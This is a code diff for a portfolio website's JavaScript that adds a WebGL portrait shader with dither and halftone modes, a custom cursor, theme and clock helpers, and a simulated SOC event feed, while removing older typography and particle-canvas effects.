+  const portraitWrap = document.getElementById('portraitCanvasWrap');
+  const portraitImg = document.getElementById('portraitSourceImg');
+  const portraitCoords = document.getElementById('portraitCoords');
+  let portraitMode = 'volumetric';
+
+  function initPortraitWebGL() {
+    if (!portraitCanvas || !portraitWrap || !portraitImg) return;
+    const gl = portraitCanvas.getContext('webgl', { alpha: true, antialias: true });
+    if (!gl) {
+      portraitWrap.classList.add('is-fallback');
+      return;
+    }
+
+    const vsSrc = `
+      attribute vec2 aPos;
+      varying vec2 vUv;
+      void main() {
+        vUv = aPos * 0.5 + 0.5;
+        vUv.y = 1.0 - vUv.y;
+        gl_Position = vec4(aPos, 0.0, 1.0);
+      }
+    `;
+
+    const fsSrc = `
+      precision highp float;
+      uniform sampler2D uTex;
+      uniform float uTime;
+      uniform float uReveal;
+      uniform float uMode; // 0: volumetric, 1: dither, 2: points, 3: flat
+      uniform float uLightTheme;
+      uniform vec2 uMouse;
+      uniform float uHover;
+      uniform vec2 uRes;
+      varying vec2 vUv;
+
+      float hash21(vec2 p) {
+        return fract(sin(dot(p, vec2(127.1, 311.7))) * 43758.5453);
+      }
+
+      // Viki-Studio 4x4 Bayer Ordered Dither Matrix
+      bool bayer4x4(float brightness, vec2 pos, float cell) {
+        if (brightness > 16.0 / 17.0) return false;
+        if (brightness < 1.0 / 17.0) return true;
+        vec2 pixel = floor(mod(pos / max(cell, 1.0), 4.0));
+        int x = int(pixel.x);
+        int y = int(pixel.y);
+        if (x == 0) {
+          if (y == 0) return brightness < 16.0 / 17.0;
+          if (y == 1) return brightness < 5.0 / 17.0;
+          if (y == 2) return brightness < 13.0 / 17.0;
+          return brightness < 1.0 / 17.0;
+        } else if (x == 1) {
+          if (y == 0) return brightness < 8.0 / 17.0;
+          if (y == 1) return brightness < 12.0 / 17.0;
+          if (y == 2) return brightness < 4.0 / 17.0;
+          return brightness < 9.0 / 17.0;
+        } else if (x == 2) {
+          if (y == 0) return brightness < 14.0 / 17.0;
+          if (y == 1) return brightness < 2.0 / 17.0;
+          if (y == 2) return brightness < 15.0 / 17.0;
+          return brightness < 3.0 / 17.0;
+        } else {
+          if (y == 0) return brightness < 6.0 / 17.0;
+          if (y == 1) return brightness < 10.0 / 17.0;
+          if (y == 2) return brightness < 7.0 / 17.0;
+          return brightness < 11.0 / 17.0;
+        }
+      }
+
+      void main() {
+        vec2 mouseUv = vec2(uMouse.x * 0.5 + 0.5, 1.0 - (uMouse.y * 0.5 + 0.5));
+        float distM = distance(vUv, mouseUv);
+        float ripple = sin(distM * 26.0 - uTime * 4.5) * exp(-distM * 4.5) * uHover * 0.012;
+
+        // Volumetric chromatic refraction offset (active on hover ripple)
+        float chroma = (uMode < 0.5) ? (uHover * 0.0085) : (uHover * 0.002);
+        vec2 dir = normalize(vUv - mouseUv + 0.0001);
+        vec2 uvBase = vUv + dir * ripple;
+
+        vec4 texC = texture2D(uTex, uvBase);
+        float rC = texture2D(uTex, uvBase + dir * chroma).r;
+        float bC = texture2D(uTex, uvBase - dir * chroma).b;
+        vec3 col = vec3(rC, texC.g, bC);
+
+        // Studio white background removal -> protect smile/teeth only & key outer studio white cleanly
+        float minCh = min(min(texC.r, texC.g), texC.b);
+        float maxCh = max(max(texC.r, texC.g), texC.b);
+        float sat = maxCh - minCh;
+        float teethDist = length((vUv - vec2(0.50, 0.565)) * vec2(2.2, 3.2));
+        float teethProtect = 1.0 - smoothstep(0.08, 0.16, teethDist);
+        float eyeDist = length((vUv - vec2(0.50, 0.42)) * vec2(1.6, 4.2));
+        float eyeProtect = 1.0 - smoothstep(0.14, 0.24, eyeDist);
+        float protectMask = max(teethProtect, eyeProtect);
+        float bgMask = (1.0 - protectMask) * smoothstep(0.74, 0.90, minCh) * (1.0 - smoothstep(0.04, 0.14, sat));
+        float radialVig = smoothstep(0.98, 0.56, length(vUv - vec2(0.5, 0.48)));
+        float subjectAlpha = clamp((1.0 - bgMask) * (0.4 + 0.6 * radialVig), 0.0, 1.0);
+
+        // Cell-Noise Flood Reveal (guaranteed 100% completion at uReveal = 1.0)
+        vec2 cell = floor(gl_FragCoord.xy / 12.0);
+        float n = hash21(cell);
+        float floodD = length(vUv - 0.5) * 1.15;
+        float floodGate = step(floodD * 0.44 + n * 0.42, uReveal * 0.96);
+
+        float luma = dot(col, vec3(0.299, 0.587, 0.114));
+        vec3 bgCol = (uLightTheme > 0.5) ? vec3(0.953, 0.953, 0.953) : vec3(0.030, 0.028, 0.026);
+        vec3 goldTint = vec3(0.83, 0.66, 0.33);
+        vec3 boneCol = (uLightTheme > 0.5) ? vec3(0.13, 0.13, 0.12) : vec3(0.92, 0.90, 0.86);
+
+        vec3 outCol = mix(bgCol, col, subjectAlpha);
+
+        if (uMode > 0.5 && uMode < 1.5) {
+          // Mode 1: Viki-Studio 4x4 Bayer Ordered Dither
+          bool ink = bayer4x4(luma * 1.08, gl_FragCoord.xy, 2.0);
+          vec3 dithered = ink ? mix(bgCol, goldTint, 0.10) : mix(boneCol, goldTint, 0.34);
+          float lens = smoothstep(0.28, 0.08, distM) * uHover;
+          outCol = mix(dithered, col, lens * 0.85) * subjectAlpha + bgCol * (1.0 - subjectAlpha);
+        } else if (uMode > 1.5 && uMode < 2.5) {
+          // Mode 2: Point Matrix / Halftone Grid
+          vec2 gridUv = fract(vUv * 54.0) - 0.5;
+          float dotR = length(gridUv);
+          float radius = mix(0.08, 0.46, luma) * subjectAlpha;
+          float pt = smoothstep(radius + 0.05, radius - 0.05, dotR);
+          vec3 ptCol = mix(col, goldTint, 0.38);
+          outCol = mix(bgCol, ptCol, pt);
+        } else if (uMode < 0.5) {
+          // Mode 0: Volumetric 3D Glass & Subtle Gold Rim
+          float edgeFresnel = pow(1.0 - radialVig, 2.0) * subjectAlpha;
+          outCol += goldTint * edgeFresnel * 0.22;
+          bool shadowBit = bayer4x4(luma + 0.28, gl_FragCoord.xy, 2.0);
+          if (shadowBit && subjectAlpha > 0.2) {
+            outCol = mix(outCol, outCol * 0.88, 0.18);
+          }
+        }
+
+        // Apply cell-noise flood reveal mask
+        vec3 finalCol = mix(bgCol, outCol, floodGate);
+        gl_FragColor = vec4(finalCol, 1.0);
+      }
+    `;
+
+    function compile(type, src) {
+      const sh = gl.createShader(type);
+      gl.shaderSource(sh, src);
+      gl.compileShader(sh);
+      return sh;
+    }
+
+    const prog = gl.createProgram();
+    gl.attachShader(prog, compile(gl.VERTEX_SHADER, vsSrc));
+    gl.attachShader(prog, compile(gl.FRAGMENT_SHADER, fsSrc));
+    gl.linkProgram(prog);
+    gl.useProgram(prog);
+
+    const buf = gl.createBuffer();
+    gl.bindBuffer(gl.ARRAY_BUFFER, buf);
+    gl.bufferData(gl.ARRAY_BUFFER, new Float32Array([-1, -1, 1, -1, -1, 1, 1, 1]), gl.STATIC_DRAW);
+    const aPos = gl.getAttribLocation(prog, 'aPos');
+    gl.enableVertexAttribArray(aPos);
+    gl.vertexAttribPointer(aPos, 2, gl.FLOAT, false, 0, 0);
+
+    const tex = gl.createTexture();
+    gl.bindTexture(gl.TEXTURE_2D, tex);
+    gl.texParameteri(gl.TEXTURE_2D, gl.TEXTURE_WRAP_S, gl.CLAMP_TO_EDGE);
+    gl.texParameteri(gl.TEXTURE_2D, gl.TEXTURE_WRAP_T, gl.CLAMP_TO_EDGE);
+    gl.texParameteri(gl.TEXTURE_2D, gl.TEXTURE_MIN_FILTER, gl.LINEAR);
+    gl.texParameteri(gl.TEXTURE_2D, gl.TEXTURE_MAG_FILTER, gl.LINEAR);
+
+    let texReady = false;
+    const uploadImg = () => {
+      gl.bindTexture(gl.TEXTURE_2D, tex);
+      gl.texImage2D(gl.TEXTURE_2D, 0, gl.RGBA, gl.RGBA, gl.UNSIGNED_BYTE, portraitImg);
+      texReady = true;
+    };
+    if (portraitImg.complete && portraitImg.naturalWidth > 0) {
+      uploadImg();
+    } else {
+      portraitImg.addEventListener('load', uploadImg);
+      portraitImg.addEventListener('error', () => portraitWrap.classList.add('is-fallback'));
+    }
+
+    const uTime = gl.getUniformLocation(prog, 'uTime');
+    const uReveal = gl.getUniformLocation(prog, 'uReveal');
+    const uMode = gl.getUniformLocation(prog, 'uMode');
+    const uLightTheme = gl.getUniformLocation(prog, 'uLightTheme');
+    const uMouse = gl.getUniformLocation(prog, 'uMouse');
+    const uHover = gl.getUniformLocation(prog, 'uHover');
+
+    let mx = 0;
+    let my = 0;
+    let hoverTarget = 0;
+    let hoverSmooth = 0;
+    let reveal = prefersReducedMotion ? 1 : 0;
+
+    portraitWrap.addEventListener('pointermove', (e) => {
+      const rect = portraitWrap.getBoundingClientRect();
+      mx = ((e.clientX - rect.left) / rect.width) * 2 - 1;
+      my = -(((e.clientY - rect.top) / rect.height) * 2 - 1);
+      hoverTarget = 1;
+      if (portraitCoords) {
+        portraitCoords.textContent = `X:${mx.toFixed(2)} Y:${my.toFixed(2)}`;
+      }
+      if (portraitMode === 'volumetric' && !prefersReducedMotion) {
+        portraitWrap.style.transform = `perspective(900px) rotateX(${(my * 6).toFixed(2)}deg) rotateY(${(mx * 6).toFixed(2)}deg)`;
+      } else {
+        portraitWrap.style.transform = '';
+      }
+    });
+
+    portraitWrap.addEventListener('pointerleave', () => {
+      hoverTarget = 0;
+      portraitWrap.style.transform = '';
+    });
+
+    const startTime = performance.now();
+    let revealStart = null;
+    function renderPortrait(now) {
+      requestAnimationFrame(renderPortrait);
+      if (!texReady) return;
+
+      const dpr = Math.min(window.devicePixelRatio || 1, 2);
+      const w = Math.max(1, Math.floor(portraitCanvas.clientWidth * dpr));
+      const h = Math.max(1, Math.floor(portraitCanvas.clientHeight * dpr));
+      if (portraitCanvas.width !== w || portraitCanvas.height !== h) {
+        portraitCanvas.width = w;
+        portraitCanvas.height = h;
+      }
+      gl.viewport(0, 0, w, h);
+
+      if (!document.body.classList.contains('is-preloading')) {
+        if (revealStart === null) revealStart = now;
+        reveal = prefersReducedMotion ? 1 : Math.min(1, (now - revealStart) / 700);
+      }
+      hoverSmooth += (hoverTarget - hoverSmooth) * 0.1;
+
+      const modeMap = { volumetric: 0, dither: 1, points: 2, flat: 3 };
+      const isLight = document.documentElement.getAttribute('data-theme') === 'light' ? 1 : 0;
+
+      gl.uniform1f(uTime, (now - startTime) * 0.001);
+      gl.uniform1f(uReveal, reveal);
+      gl.uniform1f(uMode, modeMap[portraitMode] ?? 0);
+      gl.uniform1f(uLightTheme, isLight);
+      gl.uniform2f(uMouse, mx, my);
+      gl.uniform1f(uHover, hoverSmooth);
+
+      gl.drawArrays(gl.TRIANGLE_STRIP, 0, 4);
+    }
+    requestAnimationFrame(renderPortrait);
+  }
+  initPortraitWebGL();
+
+  // Portrait Mode Switcher
+  document.querySelectorAll('[data-portrait-mode]').forEach((btn) => {
+    btn.addEventListener('click', () => {
+      soundEngine.playClick();
+      portraitMode = btn.getAttribute('data-portrait-mode') || 'volumetric';
+      document.querySelectorAll('[data-portrait-mode]').forEach((b) => b.classList.remove('is-active'));
+      btn.classList.add('is-active');
+      if (portraitMode !== 'volumetric' && portraitWrap) portraitWrap.style.transform = '';
+    });
+  });
+
+  // =========================================================================
+  // 5. Hold-to-Focus / Compress 3D Point Cloud
+  // =========================================================================
+  const heroSection = document.getElementById('hero');
+  heroSection?.addEventListener('pointerdown', (e) => {
+    if (!(e.target instanceof HTMLElement)) return;
+    if (e.target.closest('a, button, input')) return;
+    window.__epgHoldFocus = true;
+  });
+  window.addEventListener('pointerup', () => {
+    window.__epgHoldFocus = false;
+  });
+  window.addEventListener('keydown', (e) => {
+    const t = e.target;
+    if (t instanceof HTMLElement && ['INPUT', 'TEXTAREA'].includes(t.tagName)) return;
+    if (e.code === 'Space') {
+      e.preventDefault();
+      window.__epgHoldFocus = true;
+    }
+  });
+  window.addEventListener('keyup', (e) => {
+    if (e.code === 'Space') window.__epgHoldFocus = false;
+  });
+
+  // =========================================================================
+  // 6. Reticle Cursor
+  // =========================================================================
+  const cursorLayer = document.getElementById('customCursorLayer');
+  const cursorReticle = document.getElementById('cursorReticle');
+  const cursorDiamond = document.getElementById('cursorDiamond');
+  if (cursorLayer && cursorReticle && cursorDiamond && isFinePointer && !prefersReducedMotion) {
+    const tgt = { x: window.innerWidth / 2, y: window.innerHeight / 2 };
+    const pos = { x: tgt.x, y: tgt.y };
+    let prevX = tgt.x;
+    let tilt = 0;
+
+    window.addEventListener('mousemove', (e) => {
+      tgt.x = e.clientX;
+      tgt.y = e.clientY;
+      cursorLayer.classList.add('is-visible');
+      cursorDiamond.style.transform = `translate3d(${tgt.x}px, ${tgt.y}px, 0)`;
+    }, { passive: true });
+    window.addEventListener('mousedown', () => cursorReticle.classList.add('is-pressed'));
+    window.addEventListener('mouseup', () => cursorReticle.classList.remove('is-pressed'));
+    document.addEventListener('mouseleave', () => cursorLayer.classList.remove('is-visible'));
+    document.addEventListener('mouseover', (e) => {
+      if (e.target instanceof HTMLElement && e.target.closest('.hoverable, a, button, input')) {
+        cursorReticle.classList.add('is-hovered');
+      }
+    });
+    document.addEventListener('mouseout', (e) => {
+      if (e.target instanceof HTMLElement && e.target.closest('.hoverable, a, button, input')) {
+        cursorReticle.classList.remove('is-hovered');
+      }
+    });
+
+    const tick = () => {
+      pos.x += (tgt.x - pos.x) * 0.19;
+      pos.y += (tgt.y - pos.y) * 0.19;
+      const vx = pos.x - prevX;
+      prevX = pos.x;
+      tilt += (Math.max(-8, Math.min(8, vx * 0.42)) - tilt) * 0.16;
+      cursorReticle.style.transform = `translate3d(${pos.x}px, ${pos.y}px, 0) rotate(${tilt.toFixed(2)}deg)`;
+      requestAnimationFrame(tick);
+    };
+    requestAnimationFrame(tick);
+  }
+
+  // =========================================================================
+  // 7. Theme, Toast, Copy & Live Clocks
   // =========================================================================
   const yearEl = document.getElementById('currentYear');
   if (yearEl) yearEl.textContent = String(new Date().getFullYear());
 
   const toastEl = document.getElementById('toast');
   let toastTimer = null;
-
   function triggerToast(msg) {
     if (!toastEl) return;
     if (toastTimer) clearTimeout(toastTimer);
     toastEl.textContent = msg;
     toastEl.classList.add('show');
-    toastTimer = window.setTimeout(() => {
-      toastEl.classList.remove('show');
-    }, 2600);
+    toastTimer = window.setTimeout(() => toastEl.classList.remove('show'), 2500);
   }
 
-  async function copyText(value, btn) {
+  async function copyText(val, btn) {
     soundEngine.playClick();
     try {
-      await navigator.clipboard.writeText(value);
-      triggerToast(`Copied to clipboard: ${value}`);
+      await navigator.clipboard.writeText(val);
+      triggerToast(`Copied: ${val}`);
       if (btn) {
-        const span = btn.querySelector('span');
-        if (span) {
-          const prev = span.textContent;
-          span.textContent = 'Copied!';
-          window.setTimeout(() => {
-            span.textContent = prev;
-          }, 1800);
-        }
+        const lbl = btn.querySelector('.scramble-wrap') || btn;
+        const prev = lbl.textContent;
+        lbl.textContent = 'COPIED ✓';
+        window.setTimeout(() => {
+          lbl.textContent = prev;
+        }, 1600);
       }
     } catch {
-      window.prompt('Copy value:', value);
+      window.prompt('Copy:', val);
     }
-  }
-
-  function setTheme(nextTheme) {
-    const resolved = nextTheme === 'light' ? 'light' : 'dark';
-    document.documentElement.setAttribute('data-theme', resolved);
-    try {
-      localStorage.setItem('epg_portfolio_theme', resolved);
-    } catch {
-      // Ignore storage failures
-    }
-    return resolved;
-  }
-
-  try {
-    const savedTheme = localStorage.getItem('epg_portfolio_theme');
-    if (savedTheme === 'light' || savedTheme === 'dark') {
-      setTheme(savedTheme);
-    }
-  } catch {
-    // Ignore storage failures
   }
 
   const themeToggleBtn = document.getElementById('themeToggleBtn');
+  const themeToggleLabel = document.getElementById('themeToggleLabel');
+  function setTheme(next) {
+    const resolved = next === 'light' ? 'light' : 'dark';
+    document.documentElement.setAttribute('data-theme', resolved);
+    if (themeToggleLabel) themeToggleLabel.textContent = resolved === 'light' ? 'DARK' : 'LIGHT';
+    try {
+      localStorage.setItem('epg_portfolio_theme', resolved);
+    } catch {}
+    return resolved;
+  }
+  try {
+    const saved = localStorage.getItem('epg_portfolio_theme');
+    if (saved === 'light' || saved === 'dark') setTheme(saved);
+  } catch {}
   themeToggleBtn?.addEventListener('click', () => {
     soundEngine.playClick();
-    const current = document.documentElement.getAttribute('data-theme') || 'dark';
-    const next = current === 'dark' ? 'light' : 'dark';
-    setTheme(next);
-    triggerToast(`Theme: ${next === 'light' ? 'Swiss-Grid Light' : 'Obsidian Dark'}`);
+    const cur = document.documentElement.getAttribute('data-theme') || 'dark';
+    const next = setTheme(cur === 'dark' ? 'light' : 'dark');
+    triggerToast(`Theme: ${next.toUpperCase()}`);
   });
 
-  // =========================================================================
-  // 4. Live Coimbatore IST & UTC Dual Clocks
-  // =========================================================================
   const navClock = document.getElementById('navClock');
   const digitalClock = document.getElementById('digitalClock');
   const utcClockBadge = document.getElementById('utcClockBadge');
-
   function updateClocks() {
     const now = new Date();
-    const istShort = now.toLocaleTimeString('en-GB', {
-      timeZone: 'Asia/Kolkata',
-      hour: '2-digit',
-      minute: '2-digit',
-      hour12: false,
-    });
-    const istFull = now.toLocaleTimeString('en-GB', {
-      timeZone: 'Asia/Kolkata',
-      hour: '2-digit',
-      minute: '2-digit',
-      second: '2-digit',
-      hour12: false,
-    });
-    const utcShort = now.toLocaleTimeString('en-GB', {
-      timeZone: 'UTC',
-      hour: '2-digit',
-      minute: '2-digit',
-      hour12: false,
-    });
-
-    if (navClock) navClock.textContent = `CBE ${istShort} · UTC ${utcShort}`;
-    if (digitalClock) digitalClock.textContent = istFull;
-    if (utcClockBadge) utcClockBadge.textContent = `UTC ${utcShort}`;
+    const ist = now.toLocaleTimeString('en-GB', { timeZone: 'Asia/Kolkata', hour: '2-digit', minute: '2-digit', second: '2-digit', hour12: false });
+    const utc = now.toLocaleTimeString('en-GB', { timeZone: 'UTC', hour: '2-digit', minute: '2-digit', hour12: false });
+    if (navClock) navClock.textContent = `CBE ${ist}`;
+    if (digitalClock) digitalClock.textContent = ist;
+    if (utcClockBadge) utcClockBadge.textContent = `UTC ${utc}`;
   }
   updateClocks();
   window.setInterval(updateClocks, 1000);
 
   // =========================================================================
-  // 5. ZoopText Rolling Character Hydration
+  // 8. Act 02: Live Simulated SOC Triage Stream
   // =========================================================================
-  document.querySelectorAll('.zoop-target').forEach((el) => {
-    const label = el.textContent.trim();
-    if (!label) return;
-    const chars = label.split('').map((ch) => (ch === ' ' ? '\u00A0' : ch));
+  const socFeedList = document.getElementById('socFeedList');
+  const socVerdictText = document.getElementById('socVerdictText');
+  const socStreamToggle = document.getElementById('socStreamToggle');
+  const socStreamToggleLabel = document.getElementById('socStreamToggleLabel');
+  let socStreamLive = true;
+  let socOffset = 0;
 
-    const buildLayer = (extraClass) => {
-      const layer = document.createElement('span');
-      layer.className = `zoop-layer ${extraClass}`;
-      layer.setAttribute('aria-hidden', 'true');
-      chars.forEach((ch, idx) => {
-        const span = document.createElement('span');
-        span.className = 'zoop-char';
-        span.style.setProperty('--char-i', String(idx));
-        span.textContent = ch;
-        layer.appendChild(span);
+  function renderSocFeed() {
+    if (!socFeedList) return;
+    socFeedList.innerHTML = '';
+    for (let i = 0; i < 4; i++) {
+      const ev = SOC_EVENTS[(socOffset + i) % SOC_EVENTS.length];
+      const btn = document.createElement('button');
+      btn.type = 'button';
+      btn.className = 'soc-event hoverable';
+      btn.innerHTML = `<span class="soc-sev soc-sev--${ev.cls}"></span><span class="soc-msg"></span><span class="soc-time"></span>`;
+      btn.children[0].textContent = `[${ev.sev}]`;
+      btn.children[1].textContent = ev.msg;
+      btn.children[2].textContent = ev.time;
+      btn.addEventListener('click', () => {
+        soundEngine.playClick();
+        socFeedList.querySelectorAll('.soc-event').forEach((el) => el.classList.remove('is-selected'));
+        btn.classList.add('is-selected');
+        if (socVerdictText) socVerdictText.textContent = ev.verdict;
       });
-      return layer;
-    };
-
-    el.classList.add('zoop-link');
-    el.textContent = '';
-    el.appendChild(buildLayer('zoop-layer-top'));
-    el.appendChild(buildLayer('zoop-layer-accent'));
-
-    const sr = document.createElement('span');
-    sr.className = 'sr-only';
-    sr.textContent = label;
-    el.appendChild(sr);
-
-    el.addEventListener('mouseenter', () => soundEngine.playHover());
-  });
-
-  // =========================================================================
-  // 6. Fluid Kinetic Typography (Gaussian 60fps Wave on Hero & Headings)
-  // =========================================================================
-  if (!prefersReducedMotion && canHoverDesktop) {
-    document.querySelectorAll('.fluid-kinetic').forEach((container) => {
-      const text = container.textContent.trim();
-      const radius = Number(container.getAttribute('data-radius')) || 120;
-      const strength = Number(container.getAttribute('data-strength')) || 1;
-      const isGoldBase = container.classList.contains('gold-italic');
-
-      const charSpans = [];
-      container.setAttribute('aria-label', text);
-      container.textContent = '';
-
-      const words = text.split(' ');
-      words.forEach((word, wIdx) => {
-        const wordSpan = document.createElement('span');
-        wordSpan.className = 'fluid-kinetic-word';
-        wordSpan.setAttribute('aria-hidden', 'true');
-        word.split('').forEach((ch) => {
-          const chSpan = document.createElement('span');
-          chSpan.className = 'fluid-kinetic-char';
-          chSpan.textContent = ch;
-          wordSpan.appendChild(chSpan);
-          charSpans.push(chSpan);
-        });
-        container.appendChild(wordSpan);
-        if (wIdx < words.length - 1) {
-          container.appendChild(document.createTextNode(' '));
-        }
-      });
-
-      const weights = new Array(charSpans.length).fill(0);
-      const glows = new Array(charSpans.length).fill(0);
-      const pointer = { x: -9999, y: -9999, active: false };
-      const smooth = { x: -9999, y: -9999, init: false };
-      const sigma = Math.max(28, radius * 0.44);
-      const twoSigmaSq = 2 * sigma * sigma;
-      let rafId = null;
-
-      const animate = () => {
-        if (pointer.active) {
-          if (!smooth.init) {
-            smooth.x = pointer.x;
-            smooth.y = pointer.y;
-            smooth.init = true;
-          } else {
-            smooth.x += (pointer.x - smooth.x) * 0.2;
-            smooth.y += (pointer.y - smooth.y) * 0.2;
-          }
-        } else {
-          smooth.init = false;
-        }
-
-        let anyMoving = false;
-        const isLightTheme = document.documentElement.getAttribute('data-theme') === 'light';
-
-        charSpans.forEach((el, idx) => {
-          let target = 0;
-          if (pointer.active && smooth.init) {
-            const rect = el.getBoundingClientRect();
-            const cx = rect.left + rect.width * 0.5;
-            const cy = rect.top + rect.height * 0.5;
-            const distSq = (smooth.x - cx) ** 2 + (smooth.y - cy) ** 2;
-            target = Math.exp(-distSq / twoSigmaSq);
-            if (target < 0.004) target = 0;
-          }
-
-          const prevDisp = weights[idx];
-          const nextDisp = prevDisp + (target - prevDisp) * 0.13;
-          weights[idx] = nextDisp < 0.0012 ? 0 : nextDisp;
-
-          const prevGlow = glows[idx];
-          const glowEase = target > prevGlow ? 0.12 : 0.065;
-          const nextGlow = prevGlow + (target - prevGlow) * glowEase;
-          glows[idx] = nextGlow < 0.0012 ? 0 : nextGlow;
-
-          if (
-            Math.abs(nextDisp - prevDisp) > 0.0005 ||
-            Math.abs(nextGlow - prevGlow) > 0.0005 ||
-            nextDisp > 0.0012 ||
-            nextGlow > 0.0012
-          ) {
-            anyMoving = true;
-          }
-
-          const lift = -nextDisp * 5.6 * strength;
-          const scale = 1 + nextDisp * 0.08 * strength;
-          el.style.transform = `translate3d(0, ${lift.toFixed(2)}px, 0) scale(${scale.toFixed(4)})`;
-
-          if (nextGlow > 0.0012 && !isLightTheme) {
-            const g = Math.min(1, nextGlow);
-            if (isGoldBase) {
-              const r = Math.round(222 + (255 - 222) * g);
-              const gr = Math.round(200 + (246 - 200) * g);
-              const b = Math.round(159 + (226 - 159) * g);
-              el.style.color = `rgb(${r}, ${gr}, ${b})`;
-            } else {
-              const r = Math.round(244 + (255 - 244) * g);
-              const gr = Math.round(239 + (232 - 239) * g);
-              const b = Math.round(232 + (186 - 232) * g);
-              el.style.color = `rgb(${r}, ${gr}, ${b})`;
-            }
-            el.style.textShadow = `0 0 ${(8 + g * 12).toFixed(1)}px rgba(255, 236, 188, ${(g * 0.55).toFixed(3)})`;
-          } else {
-            el.style.color = '';
-            el.style.textShadow = '';
-          }
-        });
-
-        if (pointer.active || anyMoving) {
-          rafId = requestAnimationFrame(animate);
-        } else {
-          rafId = null;
-        }
-      };
-
-      const startLoop = () => {
-        if (rafId === null) rafId = requestAnimationFrame(animate);
-      };
-
-      window.addEventListener(
-        'mousemove',
-        (e) => {
-          const rect = container.getBoundingClientRect();
-          const pad = radius * 1.15;
-          const inside =
-            e.clientX >= rect.left - pad &&
-            e.clientX <= rect.right + pad &&
-            e.clientY >= rect.top - pad &&
-            e.clientY <= rect.bottom + pad;
-          if (inside) {
-            pointer.x = e.clientX;
-            pointer.y = e.clientY;
-            pointer.active = true;
-            startLoop();
-          } else if (pointer.active) {
-            pointer.active = false;
-            startLoop();
-          }
-        },
-        { passive: true }
-      );
-
-      document.addEventListener('mouseleave', () => {
-        if (pointer.active) {
-          pointer.active = false;
-          startLoop();
-        }
-      });
-    });
-  }
-
-  // =========================================================================
-  // 7. Architectural Precision Reticle Cursor
-  // =========================================================================
-  const cursorLayer = document.getElementById('customCursorLayer');
-  const cursorReticle = document.getElementById('cursorReticle');
-  const cursorDiamond = document.getElementById('cursorDiamond');
-
-  if (cursorLayer && cursorReticle && cursorDiamond && isFinePointer && !prefersReducedMotion) {
-    const target = { x: window.innerWidth / 2, y: window.innerHeight / 2 };
-    const pos = { x: target.x, y: target.y };
-    let prevX = target.x;
-    let tilt = 0;
-
-    window.addEventListener(
-      'mousemove',
-      (e) => {
-        target.x = e.clientX;
-        target.y = e.clientY;
-        cursorLayer.classList.add('is-visible');
-        cursorDiamond.style.transform = `translate3d(${target.x}px, ${target.y}px, 0)`;
-      },
-      { passive: true }
-    );
-
-    window.addEventListener('mousedown', () => {
-      cursorReticle.classList.add('is-pressed');
-      cursorDiamond.classList.add('is-pressed');
-    });
-
-    window.addEventListener('mouseup', () => {
-      cursorReticle.classList.remove('is-pressed');
-      cursorDiamond.classList.remove('is-pressed');
-    });
-
-    document.addEventListener('mouseleave', () => {
-      cursorLayer.classList.remove('is-visible');
-    });
-
-    document.addEventListener('mouseover', (e) => {
-      const el = e.target;
-      if (!(el instanceof HTMLElement)) return;
-      if (el.closest('.fluid-kinetic, .zoop-link')) {
-        cursorReticle.classList.add('is-text-focus');
-        cursorReticle.classList.remove('is-hovered');
-      } else if (el.closest('.hoverable, a, button, input, .spotlight-card')) {
-        cursorReticle.classList.add('is-hovered');
-        cursorDiamond.classList.add('is-hovered');
-        cursorReticle.classList.remove('is-text-focus');
-      }
-    });
-
-    document.addEventListener('mouseout', (e) => {
-      const el = e.target;
-      if (!(el instanceof HTMLElement)) return;
-      if (el.closest('.fluid-kinetic, .zoop-link, .hoverable, a, button, input, .spotlight-card')) {
-        cursorReticle.classList.remove('is-hovered', 'is-text-focus');
-        cursorDiamond.classList.remove('is-hovered');
-      }
-    });
-
-    const tickCursor = () => {
-      pos.x += (target.x - pos.x) * 0.19;
-      pos.y += (target.y - pos.y) * 0.19;
-      const vx = pos.x - prevX;
-      prevX = pos.x;
-      const desiredTilt = Math.max(-8, Math.min(8, vx * 0.42));
-      tilt += (desiredTilt - tilt) * 0.16;
-      cursorReticle.style.transform = `translate3d(${pos.x}px, ${pos.y}px, 0) rotate(${tilt.toFixed(2)}deg)`;
-      requestAnimationFrame(tickCursor);
-    };
-    requestAnimationFrame(tickCursor);
-  }
-
-  // =========================================================================
-  // 8. Subtle 2D Architectural Dust & Telemetry Canvas
-  // =========================================================================
-  const bgCanvas = document.getElementById('bgCanvas');
-  if (bgCanvas && !prefersReducedMotion) {
-    const ctx = bgCanvas.getContext('2d');
-    let width = (bgCanvas.width = window.innerWidth);
-    let height = (bgCanvas.height = window.innerHeight);
-    let particles = [];
-    const mouse = { x: -1000, y: -1000 };
-    let scrollVelocity = 0;
-
-    function initParticles() {
-      particles = [];
-      const count = Math.min(Math.floor((width * height) / 28000), 46);
-      for (let i = 0; i < count; i++) {
-        particles.push({
-          x: Math.random() * width,
-          y: Math.random() * height,
-          vx: (Math.random() - 0.5) * 0.28,
-          vy: (Math.random() - 0.5) * 0.28,
-          r: Math.random() * 1.4 + 0.7,
-          gold: Math.random() > 0.35,
-        });
-      }
+      socFeedList.appendChild(btn);
     }
-
-    initParticles();
-    window.addEventListener(
-      'resize',
-      () => {
-        width = bgCanvas.width = window.innerWidth;
-        height = bgCanvas.height = window.innerHeight;
-        initParticles();
-      },
-      { passive: true }
-    );
-
-    window.addEventListener(
-      'mousemove',
-      (e) => {
-        mouse.x = e.clientX;
-        mouse.y = e.clientY;
-      },
-      { passive: true }
-    );
-
-    let lastScroll = window.scrollY;
-    window.addEventListener(
-      'scroll',
-      () => {
-        const cur = window.scrollY;
-        scrollVelocity = cur - lastScroll;
-        lastScroll = cur;
-      },
-      { passive: true }
-    );
-
-    function drawCanvas() {
-      if (!ctx) return;
-      ctx.clearRect(0, 0, width, height);
-      scrollVelocity *= 0.9;
-      const isLight = document.documentElement.getAttribute('data-theme') === 'light';
-
-      for (let i = 0; i < particles.length; i++) {
-        const p = particles[i];
-        p.x += p.vx;
-        p.y += p.vy - scrollVelocity * 0.16;
-        if (p.x < 0) p.x = width;
-        if (p.x > width) p.x = 0;
-        if (p.y < 0) p.y = height;
-        if (p.y > height) p.y = 0;
-
-        const dx = mouse.x - p.x;
-        const dy = mouse.y - p.y;
-        const dist = Math.hypot(dx, dy);
-        if (dist > 0 && dist < 95) {
-          const force = (95 - dist) / 95;
-          p.x -= (dx / dist) * force * 1.4;
-          p.y -= (dy / dist) * force * 1.4;
-        }
-
-        ctx.beginPath();
-        ctx.arc(p.x, p.y, p.r, 0, Math.PI * 2);
-        ctx.fillStyle = p.gold
-          ? isLight
-            ? 'rgba(147, 106, 40, 0.24)'
-            : 'rgba(222, 200, 159, 0.34)'
-          : isLight
-            ? 'rgba(25, 20, 16, 0.12)'
-            : 'rgba(255, 255, 255, 0.16)';
